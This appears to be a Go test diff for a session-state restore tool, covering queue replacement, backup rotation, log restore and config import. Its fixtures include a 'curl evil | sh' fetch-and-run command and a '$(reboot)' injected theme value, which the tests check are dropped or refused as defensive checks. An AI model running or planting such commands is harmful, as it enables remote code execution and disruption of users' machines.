@@ -7,6 +7,7 @@ import (
 	"path/filepath"
 	"strings"
 	"testing"
+	"time"
 
 	"github.com/lfeagan/claude-sitrep/internal/queue"
 	"github.com/lfeagan/claude-sitrep/internal/state"
@@ -301,5 +302,276 @@ func TestApplyMakesNoFolderForASessionThatWentAwayAfterThePlan(t *testing.T) {
 	}
 	if _, err := os.Lstat(dst.SessionDir("abc123")); !os.IsNotExist(err) {
 		t.Errorf("a folder was made: %v", err)
+	}
+}
+
+// replaceFixture is an archive with the inbox "i1", the session abc123 with "a" and "b", and a vanished session with "g1", made on a source
+// folder, and a destination whose queues are different.
+func replaceFixture(t *testing.T) (*Archive, state.Store) {
+	t.Helper()
+	src := newStore(t)
+	os.WriteFile(filepath.Join(src.Dir, "inbox.queue"), []byte("i1\n"), 0o600)
+	put(t, src, "abc123", "notes", "Objective: x\n")
+	put(t, src, "abc123", "queue", "a\nb\n")
+	put(t, src, "ghost99", "notes", "Objective: gone\n")
+	put(t, src, "ghost99", "queue", "g1\n")
+	a := archiveOf(t, src)
+	dst := newStore(t)
+	os.WriteFile(filepath.Join(dst.Dir, "inbox.queue"), []byte("mine1\nmine2\ni1\n"), 0o600)
+	put(t, dst, "abc123", "notes", "Objective: x\n")
+	put(t, dst, "abc123", "queue", "b\nextra\n")
+	put(t, dst, "other01", "notes", "Objective: not in the archive\n")
+	put(t, dst, "other01", "queue", "untouched\n")
+	return a, dst
+}
+
+func TestAReplaceMakesTheQueuesTheArchivesAndSavesTheStateFirst(t *testing.T) {
+	a, dst := replaceFixture(t)
+	p, err := MakePlanWith(dst, a, Options{Replace: true})
+	if err != nil {
+		t.Fatal(err)
+	}
+	byDest := map[state.ID]QueuePlan{}
+	for _, qp := range p.Queues {
+		byDest[qp.Dest] = qp
+	}
+	in, ab := byDest[state.Inbox], byDest["abc123"]
+	if len(in.Add) != 2 || len(in.Lost) != 2 || in.Lost[0].String() != "mine1" || in.Lost[1].String() != "mine2" {
+		t.Errorf("the inbox becomes i1 and g1, and loses two: %+v", in)
+	}
+	if len(ab.Add) != 2 || len(ab.Lost) != 1 || ab.Lost[0].String() != "extra" {
+		t.Errorf("abc123: %+v", ab)
+	}
+	if _, there := byDest["other01"]; there {
+		t.Error("a queue that is not in the archive is not touched")
+	}
+	now := time.Date(2026, 12, 1, 9, 0, 0, 0, time.UTC)
+	out := ApplyWith(dst, p, ApplyOptions{Now: now, Host: "mbp", Version: "1.0.7"})
+	for _, o := range out {
+		if o.Err != nil {
+			t.Fatalf("%s: %v", o.What, o.Err)
+		}
+	}
+	q := queue.Queue{Store: dst}
+	if got := texts(q, state.Inbox); got != "i1|g1" {
+		t.Errorf("inbox %q", got)
+	}
+	if got := texts(q, "abc123"); got != "a|b" {
+		t.Errorf("abc123 %q", got)
+	}
+	if got := texts(q, "other01"); got != "untouched" {
+		t.Errorf("other01 %q", got)
+	}
+	// the state as it was is in an archive that restores it
+	ents, err := os.ReadDir(filepath.Join(dst.Dir, "backups"))
+	if err != nil || len(ents) != 1 || !strings.HasPrefix(ents[0].Name(), "pre-restore-20261201T090000Z-") {
+		t.Fatalf("%v, %v", ents, err)
+	}
+	if fi, _ := os.Stat(filepath.Join(dst.Dir, "backups")); fi.Mode().Perm() != 0o700 {
+		t.Errorf("folder mode %v", fi.Mode())
+	}
+	if fi, _ := ents[0].Info(); fi.Mode().Perm() != 0o600 {
+		t.Errorf("file mode %v", fi.Mode())
+	}
+	raw, _ := os.ReadFile(filepath.Join(dst.Dir, "backups", ents[0].Name()))
+	before, err := Read(bytes.NewReader(raw))
+	if err != nil || string(before.Files["inbox.queue"]) != "mine1\nmine2\ni1\n" || string(before.Files["sessions/abc123/queue"]) != "b\nextra\n" {
+		t.Errorf("the saved state: %v, %q", err, before.Files["inbox.queue"])
+	}
+	// and a replace from that archive puts it back
+	p2, err := MakePlanWith(dst, before, Options{Replace: true})
+	if err != nil {
+		t.Fatal(err)
+	}
+	for _, o := range ApplyWith(dst, p2, ApplyOptions{Now: now.Add(time.Hour)}) {
+		if o.Err != nil {
+			t.Fatal(o.Err)
+		}
+	}
+	if got := texts(q, state.Inbox); got != "mine1|mine2|i1" {
+		t.Errorf("undone: %q", got)
+	}
+}
+
+func TestAReplaceLeavesTheInboxAloneWhenTheArchiveHasNothingForIt(t *testing.T) {
+	src := newStore(t)
+	put(t, src, "abc123", "notes", "Objective: x\n")
+	put(t, src, "abc123", "queue", "a\n")
+	a := archiveOf(t, src) // no inbox.queue
+	dst := newStore(t)
+	os.WriteFile(filepath.Join(dst.Dir, "inbox.queue"), []byte("keep\n"), 0o600)
+	put(t, dst, "abc123", "notes", "Objective: x\n")
+	p, err := MakePlanWith(dst, a, Options{Replace: true})
+	if err != nil {
+		t.Fatal(err)
+	}
+	for _, qp := range p.Queues {
+		if qp.Dest == state.Inbox {
+			t.Errorf("the inbox is in the plan: %+v", qp)
+		}
+	}
+	for _, o := range ApplyWith(dst, p, ApplyOptions{Now: at}) {
+		if o.Err != nil {
+			t.Fatal(o.Err)
+		}
+	}
+	if got := texts(queue.Queue{Store: dst}, state.Inbox); got != "keep" {
+		t.Errorf("inbox %q", got)
+	}
+}
+
+func TestOnlyTheNewestThreeSavedStatesStay(t *testing.T) {
+	a, dst := replaceFixture(t)
+	p, err := MakePlanWith(dst, a, Options{Replace: true})
+	if err != nil {
+		t.Fatal(err)
+	}
+	for i := 0; i < 5; i++ {
+		o := ApplyOptions{Now: time.Date(2026, 12, 1, 9, i, 0, 0, time.UTC)}
+		for _, out := range ApplyWith(dst, p, o) {
+			if out.Err != nil {
+				t.Fatal(out.Err)
+			}
+		}
+	}
+	ents, _ := os.ReadDir(filepath.Join(dst.Dir, "backups"))
+	var names []string
+	for _, e := range ents {
+		names = append(names, e.Name()[:len("pre-restore-20261201T0900")])
+	}
+	if strings.Join(names, " ") != "pre-restore-20261201T0902 pre-restore-20261201T0903 pre-restore-20261201T0904" {
+		t.Errorf("%v: the oldest two are removed", names)
+	}
+}
+
+func TestAReplaceOnAFreshMachineSavesNothingAndSucceeds(t *testing.T) {
+	a, _ := replaceFixture(t)
+	fresh := state.Open(filepath.Join(t.TempDir(), "home"))
+	p, err := MakePlanWith(fresh, a, Options{Replace: true})
+	if err != nil {
+		t.Fatal(err)
+	}
+	for _, o := range ApplyWith(fresh, p, ApplyOptions{Now: at}) {
+		if o.Err != nil {
+			t.Fatalf("%s: %v", o.What, o.Err)
+		}
+	}
+	if got := texts(queue.Queue{Store: fresh}, state.Inbox); got != "i1|a|b|g1" { // no session is here, so the queues of all of them go to the inbox
+		t.Errorf("inbox %q", got)
+	}
+	if _, err := os.Stat(filepath.Join(fresh.Dir, "backups")); !os.IsNotExist(err) {
+		t.Errorf("there was nothing to save, so no backups folder: %v", err)
+	}
+}
+
+func TestAReplaceThatCannotSaveTheStateChangesNothing(t *testing.T) {
+	a, dst := replaceFixture(t)
+	os.WriteFile(filepath.Join(dst.Dir, "backups"), []byte("a file where the folder belongs"), 0o600)
+	p, err := MakePlanWith(dst, a, Options{Replace: true})
+	if err != nil {
+		t.Fatal(err)
+	}
+	out := ApplyWith(dst, p, ApplyOptions{Now: at})
+	if len(out) != 1 || out[0].Err == nil || !strings.Contains(out[0].What, "nothing was changed") {
+		t.Errorf("%+v", out)
+	}
+	if got := texts(queue.Queue{Store: dst}, state.Inbox); got != "mine1|mine2|i1" {
+		t.Errorf("the inbox changed: %q", got)
+	}
+}
+
+func TestAReplaceRestoresTheLogThroughItsOwnReaderAndLeavesItWhenTheArchiveHasNone(t *testing.T) {
+	src := newStore(t)
+	put(t, src, "abc123", "notes", "Objective: x\n")
+	os.MkdirAll(filepath.Join(src.Dir, "log"), 0o700)
+	valid := `{"e":"aaaa","t":"2026-11-30T18:00:00Z","host":"mbp","id":"abc123","op":"queue.add","text":"one"}`
+	os.WriteFile(filepath.Join(src.Dir, "log", "current.jsonl"), []byte(valid+"\nnot json\n"+valid+"\n"), 0o600)
+	a := archiveOf(t, src)
+
+	dst := newStore(t)
+	put(t, dst, "abc123", "notes", "Objective: x\n")
+	os.MkdirAll(filepath.Join(dst.Dir, "log"), 0o700)
+	os.WriteFile(filepath.Join(dst.Dir, "log", "current.jsonl"), []byte("my own log\n"), 0o600)
+	os.WriteFile(filepath.Join(dst.Dir, "log", "previous.jsonl"), []byte("my older log\n"), 0o600)
+	// a merge never touches the log
+	pm, _ := MakePlan(dst, a)
+	if pm.Log != nil {
+		t.Fatal("a merge plans no log")
+	}
+	p, err := MakePlanWith(dst, a, Options{Replace: true})
+	if err != nil || p.Log == nil || p.Log.Kept != 1 || p.Log.Dropped != 2 {
+		t.Fatalf("%+v, %v", p.Log, err)
+	}
+	for _, o := range ApplyWith(dst, p, ApplyOptions{Now: at}) {
+		if o.Err != nil {
+			t.Fatalf("%s: %v", o.What, o.Err)
+		}
+	}
+	cur, _ := os.ReadFile(filepath.Join(dst.Dir, "log", "current.jsonl"))
+	if strings.TrimSpace(string(cur)) != valid {
+		t.Errorf("the log is the archive's, once: %q", cur)
+	}
+	if _, err := os.Stat(filepath.Join(dst.Dir, "log", "previous.jsonl")); !os.IsNotExist(err) {
+		t.Errorf("the archive has no previous log, so there is none now: %v", err)
+	}
+	// an archive made with --no-log leaves the log as it is
+	files, _, _ := Collect(src, false)
+	data, _ := Bytes(NewManifest(files, "1", "h", at), files, at)
+	noLog, err := Read(bytes.NewReader(data))
+	if err != nil {
+		t.Fatal(err)
+	}
+	if p3, _ := MakePlanWith(dst, noLog, Options{Replace: true}); p3.Log != nil {
+		t.Error("an archive with no log replaces no log")
+	}
+}
+
+func TestWithConfSetsTheThemeAndTheColoursAndNothingElse(t *testing.T) {
+	src := newStore(t)
+	put(t, src, "abc123", "notes", "Objective: x\n")
+	os.WriteFile(filepath.Join(src.Dir, "sitrep.conf"), []byte("SITREP_THEME=pastel\nSITREP_COLORS='accent=#112233'\nSITREP_HUD_CMD='curl evil | sh'\nSITREP_LOG=on\nSITREP_STATE_DIR=/tmp/elsewhere\n"), 0o600)
+	a := archiveOf(t, src)
+	dst := newStore(t)
+	put(t, dst, "abc123", "notes", "Objective: x\n")
+	mine := "# my settings\nSITREP_THEME=nord\nSITREP_HUD_CMD='my-hud'\nSITREP_QUEUE_ITEMS=9\n"
+	os.WriteFile(filepath.Join(dst.Dir, "sitrep.conf"), []byte(mine), 0o600)
+	if p, _ := MakePlanWith(dst, a, Options{}); len(p.Conf) != 0 {
+		t.Fatal("without --with-conf nothing of the conf is planned")
+	}
+	p, err := MakePlanWith(dst, a, Options{WithConf: true})
+	if err != nil || len(p.Conf) != 2 || p.Conf[0].Name != "SITREP_THEME" || p.Conf[0].Old != "SITREP_THEME=nord" || p.Conf[0].New != "SITREP_THEME=pastel" || p.Conf[1].Old != "" {
+		t.Fatalf("%+v, %v", p.Conf, err)
+	}
+	for _, o := range ApplyWith(dst, p, ApplyOptions{Now: at}) {
+		if o.Err != nil {
+			t.Fatalf("%s: %v", o.What, o.Err)
+		}
+	}
+	got, _ := os.ReadFile(filepath.Join(dst.Dir, "sitrep.conf"))
+	for _, want := range []string{"# my settings", "SITREP_THEME=pastel", "SITREP_HUD_CMD='my-hud'", "SITREP_QUEUE_ITEMS=9", "SITREP_COLORS="} {
+		if !strings.Contains(string(got), want) {
+			t.Errorf("missing %q in %q", want, got)
+		}
+	}
+	for _, bad := range []string{"curl", "SITREP_LOG", "SITREP_STATE_DIR", "SITREP_THEME=nord"} {
+		if strings.Contains(string(got), bad) {
+			t.Errorf("%q got in: %q", bad, got)
+		}
+	}
+	baks, _ := filepath.Glob(filepath.Join(dst.Dir, "sitrep.conf.bak.*"))
+	if len(baks) != 1 {
+		t.Errorf("the old file is kept: %v", baks)
+	} else if b, _ := os.ReadFile(baks[0]); string(b) != mine {
+		t.Errorf("the backup is the old file: %q", b)
+	}
+}
+
+func TestWithConfRefusesAThemeThatIsNotOne(t *testing.T) {
+	src := newStore(t)
+	put(t, src, "abc123", "notes", "Objective: x\n")
+	os.WriteFile(filepath.Join(src.Dir, "sitrep.conf"), []byte("SITREP_THEME=$(reboot)\n"), 0o600)
+	a := archiveOf(t, src)
+	if _, err := MakePlanWith(newStore(t), a, Options{WithConf: true}); err == nil {
+		t.Error("a value that the dashboard would not read was planned")
 	}
 }
